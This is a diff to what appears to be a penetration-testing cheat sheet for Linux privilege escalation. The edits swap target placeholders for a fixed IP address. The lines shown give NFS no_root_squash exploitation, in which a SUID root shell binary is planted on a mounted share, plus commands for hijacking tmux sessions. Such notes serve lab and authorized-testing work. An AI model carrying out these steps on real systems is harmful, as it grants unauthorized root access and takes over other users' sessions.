@@ -112,7 +112,7 @@ gcc shell.c -o root_shell
 
 # 3. Mount the vulnerable NFS share locally (as root on attacker)
 sudo mkdir -p /mnt/nfs_share
-sudo mount -t nfs <TARGET_IP>:/vulnerable_path /mnt/nfs_share
+sudo mount -t nfs 172.16.5.25:/vulnerable_path /mnt/nfs_share
 
 # 4. Copy the binary to the share and set the SUID bit
 sudo cp root_shell /mnt/nfs_share/
@@ -238,9 +238,9 @@ MISCELLANEOUS PRIVESC WORKFLOW
 
 | Goal | Command |
 |---|---|
-| Check NFS Exports | `showmount -e <TARGET_IP>` |
+| Check NFS Exports | `showmount -e 172.16.5.25` |
 | Check NFS Config | `cat /etc/exports \| grep "no_root_squash"` |
-| Mount NFS Share | `sudo mount -t nfs <IP>:/path /mnt` |
+| Mount NFS Share | `sudo mount -t nfs 172.16.5.25:/path /mnt` |
 | Compile SUID Shell | `gcc shell.c -o shell && chmod u+s shell` |
 | Find Tmux Sockets | `find / -name "*tmux*" -type s 2>/dev/null` |
 | Hijack Tmux Session | `tmux -S /path/to/socket attach` |
